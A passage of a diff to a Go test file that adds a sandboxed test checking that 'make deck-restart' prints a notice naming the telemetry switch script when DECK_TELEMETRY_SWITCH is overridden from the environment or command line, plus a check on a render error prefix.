+		t.Fatalf("create %s: %v", filepath.Dir(path), err)
+	}
+
+	writeFileMode(t, path, []byte(deckTelemetrySwitchNoticeSwitch), 0o700)
+
+	return path
+}
+
+// TestMakeDeckRestartSaysWhichTelemetrySwitchItRuns pins issue #769: DECK_TELEMETRY_SWITCH takes a value from make's
+// environment and from its command line as well as from the Makefile's own default, so a stray export - in a shell,
+// in a direnv .envrc - silently changes which program make deck-restart runs as the VM user. A run whose value is
+// not the Makefile's own default prints one line naming the switch before it runs it, and a run on the default
+// prints no such line.
+//
+// The runs are the sandbox's, as every deck-restart test of this package: the fake limactl runs the VM's command on
+// this machine, and the switch is a script the test writes at the path the variable names, so no run reaches the
+// machine's installed switch, the real deck or a VM. The default's path is the installed copy, which the machine the
+// tests run on may hold, so that run's fake limactl is in capture mode and runs nothing. Every run takes -s: make
+// echoes each recipe line, and deck-restart's own switch line names the switch, so the notice could not be told from
+// make's echo of that line in a run that echoed it.
+func TestMakeDeckRestartSaysWhichTelemetrySwitchItRuns(t *testing.T) {
+	// deckTelemetrySwitchNoticeSource is what the notice says of the value: it comes from outside the Makefile.
+	const deckTelemetrySwitchNoticeSource = "not from the Makefile"
+
+	t.Parallel()
+
+	cases := []struct {
+		name string
+		// deliver puts the switch's path where the case takes it from and returns make's arguments.
+		deliver func(t *testing.T, sb *sandbox, env map[string]string) []string
+		// defaultValue says the run takes the Makefile's own default, the installed copy: a path the machine the
+		// tests run on may hold.
+		defaultValue bool
+		// wantNotices is how many lines naming the switch the run prints: one for a value from outside the
+		// Makefile, none for the default.
+		wantNotices int
+		// wantSwitchRuns is how many times the switch itself runs, which the default's capture-mode run cannot.
+		wantSwitchRuns int
+		// why says what the case pins, for the failure messages.
+		why string
+	}{
+		{
+			name: "the value is in make's environment",
+			deliver: func(t *testing.T, sb *sandbox, env map[string]string) []string {
+				t.Helper()
+
+				env[telemetrySwitchMakeVar] = sb.writeNoticeTelemetrySwitch(t)
+
+				return []string{"deck-restart"}
+			},
+			wantNotices:    1,
+			wantSwitchRuns: 1,
+			why:            "an exported DECK_TELEMETRY_SWITCH is a value the maintainer did not write in the Makefile, and it changes which program runs as the VM user, so the run says which switch it runs before it runs it",
+		},
+		{
+			name: "the value is on make's command line",
+			deliver: func(t *testing.T, sb *sandbox, env map[string]string) []string {
+				t.Helper()
+
+				// The command line alone: baseEnv's own DECK_TELEMETRY_SWITCH would otherwise be the value make reads,
+				// and a value in the environment is what the case above pins (issue #769).
+				delete(env, telemetrySwitchMakeVar)
+
+				return []string{telemetrySwitchMakeVar + "=" + sb.writeNoticeTelemetrySwitch(t), "deck-restart"}
+			},
+			wantNotices:    1,
+			wantSwitchRuns: 1,
+			why:            "a value on make's command line overrides the Makefile's default too, and a maintainer reading the run has to see which switch those words named",
+		},
+		{
+			name: "the value is the Makefile's own default",
+			deliver: func(t *testing.T, sb *sandbox, env map[string]string) []string {
+				t.Helper()
+
+				// The default is the installed, root-owned copy of dev/telemetry-switch.sh in the VM, and the machine
+				// the tests run on may hold it: capture mode has the fake limactl record the call and run nothing, so
+				// the run still reaches the switch step and runs no switch of this machine
+				// (TestMakeVMMachineMetrics reaches the installed machine-metrics script the same way).
+				delete(env, telemetrySwitchMakeVar)
+				env["SHIFT2EU_TEST_LIMA_CAPTURE"] = filepath.Join(sb.root, "lima-capture")
+
+				return []string{"deck-restart"}
+			},
+			defaultValue: true,
+			wantNotices:  0,
+			why:          "the Makefile's own default is the switch the maintainer expects, so saying which switch runs would be noise on every deck-restart",
+		},
+	}
+
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+
+			sb := newSandbox(t)
+			sb.useFakeSystemctl(t)
+
+			env := sb.baseEnv()
+			env["PATH"] = sb.binDir + ":/usr/local/bin:/usr/bin:/bin"
+
+			wantSwitch := sb.telemetrySwitchPath()
+
+			if tc.defaultValue {
+				def, ok := makeVariable(readRepoFile(t, makefilePath), telemetrySwitchMakeVar)
+				if !ok {
+					t.Fatalf("%s declares no %s, so this case pins no default at all (issue #769)", makefilePath, telemetrySwitchMakeVar)
+				}
+
+				wantSwitch = def
+			}
+
+			args := tc.deliver(t, sb, env)
+
+			stdout, stderr, err := runMake(t, append([]string{"-s"}, args...), env)
+			if err != nil {
+				t.Fatalf("make -s %s: %v\nstdout: %s\nstderr: %s", strings.Join(args, " "), err, stdout, stderr)
+			}
+
+			log := sb.argvLogText(t)
+
+			// The recipe reached the switch step and was handed the path the case put there: without that the counts
+			// below would pin the notice of a run that never got as far as the switch (issue #769).
+			if !slices.ContainsFunc(invocations(log, "limactl"), func(call []string) bool {
+				return slices.Contains(call, wantSwitch)
+			}) {
+				t.Errorf("make -s %s ran no limactl call naming the switch %q, so the recipe never reached the step that runs it (issue #769)\nargv log:\n%s",
+					strings.Join(args, " "), wantSwitch, log)
+			}
+
+			if runs := len(invocations(log, "telemetry-switch")); runs != tc.wantSwitchRuns {
+				t.Errorf("make -s %s ran the switch %s names %d time(s), want %d (issue #769)\nargv log:\n%s",
+					strings.Join(args, " "), telemetrySwitchMakeVar, runs, tc.wantSwitchRuns, log)
+			}
+
+			streams := []struct {
+				name string
+				text string
+			}{
+				{name: "stdout", text: stdout},
+				{name: "stderr", text: stderr},
+			}
+
+			var notices []string
+
+			for _, stream := range streams {
+				for _, line := range strings.Split(stream.text, "\n") {
+					if strings.Contains(line, wantSwitch) {
+						notices = append(notices, stream.name+": "+line)
+					}
+				}
+			}
+
+			if len(notices) != tc.wantNotices {
+				t.Errorf("make -s %s printed %d line(s) naming the switch %q, want %d: %s (issue #769)\nthe lines naming it:\n%s",
+					strings.Join(args, " "), len(notices), wantSwitch, tc.wantNotices, tc.why, strings.Join(notices, "\n"))
+			}
+
+			// The notice names where the value came from, not a comparison with the default: an exported value equal
+			// to the default's path prints it too, and "not the Makefile default" would then be false (the AI
+			// review of PR #782).
+			for _, notice := range notices {
+				if !strings.Contains(notice, deckTelemetrySwitchNoticeSource) {
+					t.Errorf("make -s %s printed the notice %q, want it to say %q: the line fires on the value's origin, which may hold the default's own path (issue #769)",
+						strings.Join(args, " "), notice, deckTelemetrySwitchNoticeSource)
+				}
+			}
+
+			// And the line comes before the switch runs: the switch prints its own marker on both streams, so the
+			// stream the notice went to holds the marker too, and two lines' places in one stream are their order in
+			// the run (issue #769).
+			for _, stream := range streams {
+				ranAt := lineIndexOf(stream.text, deckTelemetrySwitchRanMarker)
+				if ranAt < 0 {
+					continue
+				}
+
+				if noticeAt := lineIndexOf(stream.text, wantSwitch); noticeAt >= 0 && noticeAt > ranAt {
+					t.Errorf("make -s %s printed the line naming the switch %q on %s at line %d, after the switch's own output at line %d: the notice has to come before the switch runs, or a maintainer reads which program ran once it already did (issue #769)\n%s:\n%s",
+						strings.Join(args, " "), wantSwitch, stream.name, noticeAt, ranAt, stream.name, stream.text)
+				}
+			}
+		})
+	}
+}
+
+// lineIndexOf returns the 0-based place of the line of output that holds want, and -1 when no line does: two lines'
+// places in the same output are their order in it, which is what a notice printed before the switch ran has to show
+// (issue #769).
+func lineIndexOf(output, want string) int {
+	at := strings.Index(output, want)
+	if at < 0 {
+		return -1
+	}
+
+	return strings.Count(output[:at], "\n")
+}
 
 // firstShellCall returns where in a Makefile's text the first $(shell ...) of a line that is no comment starts, and
 // -1 when the file runs none. A commented mention runs nothing, and the Makefile's header explains the rule in
@@ -2132,6 +3677,14 @@ func TestTelemetrySwitchRefusesATemplateWithoutTheMachineMetricsLine(t *testing.
 			t.Errorf("dev/telemetry-switch.sh's output does not name %q (%s): the run has to say which template could not be rendered and why (PR #768, PRD #646 M3)\nstdout: %s\nstderr: %s",
 				want.fragment, want.why, stdout, stderr)
 		}
+	}
+
+	// The render's failure line is the switch's own, not the machine-metrics script's: the two share the function, and a
+	// line that says `machine-metrics:` sends a maintainer reading a make deck-restart to the wrong script, which is what
+	// this run's line said before it took the caller's name (issue #771).
+	if line, ok := machineMetricsLineHolding(stderr, machineMetricsNoReceiversLine); ok && !strings.HasPrefix(line, telemetrySwitchLinePrefix) {
+		t.Errorf("dev/telemetry-switch.sh's render line reads %q, want it prefixed with %q: the render is both scripts' function, and the line that fails belongs to the one the maintainer ran (PR #768, PRD #646 M3, issue #771)\nstderr: %s",
+			line, telemetrySwitchLinePrefix, stderr)
 	}
 
 	if got := fileContent(t, h.otelcolConfig); got != before {
